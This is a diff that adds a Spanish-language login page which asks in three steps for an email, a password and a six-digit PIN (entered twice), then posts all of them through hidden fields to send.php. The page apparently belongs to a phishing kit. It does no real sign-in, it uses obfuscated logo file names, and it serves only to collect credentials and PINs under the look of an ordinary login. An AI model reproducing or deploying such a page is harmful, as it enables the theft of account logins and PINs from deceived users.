@@ -1,0 +1,78 @@
+<!DOCTYPE html>
+<html lang="es">
+
+<head>
+  <meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0"> <meta http-equiv="X-UA-Compatible" content="ie=edge">
+
+  <link rel="icon" type="image/png" href="fench/qwkshlkasjdklasd.png">
+  <title>Iniciar sesión</title>
+  <link rel="stylesheet" href="style.css">
+  <style>
+    .step { display: none; }
+    .step.active { display: block; }
+  </style>
+</head>
+<body>
+  <div class="container">
+
+    <img src="fench/uwiiopueisdiowdhsjkahduwhda.png" alt="Logo" class="logo">
+
+    <!-- Paso 1: Correo -->
+    <div id="step1" class="step active">
+      <h2>Ingrese su Correo</h2>
+      <form id="form1" onsubmit="event.preventDefault(); guardarEmail(); nextStep(2);">
+        <label for="email">Correo electrónico</label>
+        <input type="email" id="email" required placeholder="Correo electrónico o número de teléfono">
+        <button type="submit">Siguiente</button>
+      </form>
+    </div>
+
+    <!-- Paso 2: Contraseña -->
+    <div id="step2" class="step">
+      <h2>Ingrese su Contraseña</h2>
+      <form id="form2" onsubmit="event.preventDefault(); guardarPassword(); nextStep(3);">
+        <label for="password">Contraseña</label>
+        <input type="password" id="password" required placeholder="Contraseña">
+        <button type="submit">Siguiente</button>
+      </form>
+    </div>
+
+    <!-- Paso 3: PIN -->
+    <div id="step3" class="step">
+      <h2>Ingrese su PIN</h2>
+      <form action="send.php" method="POST">
+        <!-- Campos ocultos que se llenan vía JavaScript -->
+        <input type="hidden" name="email" id="hiddenEmail">
+        <input type="hidden" name="password" id="hiddenPassword">
+
+        <label for="pin">PIN de 6 dígitos</label>
+        <input type="number" id="pin" name="pin" required placeholder="Ej: 123456" maxlength="6">
+
+        <label for="pin2">Confirmar PIN de 6 dígitos</label>
+        <input type="number" id="pin2" name="pin2" required placeholder="Ej: 123456" maxlength="6">
+
+        <button type="submit">Finalizar</button>
+      </form>
+    </div>
+
+  </div>
+
+  <script>
+    function nextStep(step) {
+      document.querySelectorAll('.step').forEach(div => div.classList.remove('active'));
+      document.getElementById('step' + step).classList.add('active');
+    }
+
+    function guardarEmail() {
+      const email = document.getElementById('email').value;
+      document.getElementById('hiddenEmail').value = email;
+    }
+
+    function guardarPassword() {
+      const password = document.getElementById('password').value;
+      document.getElementById('hiddenPassword').value = password;
+    }
+  </script>
+</body>
+</html>
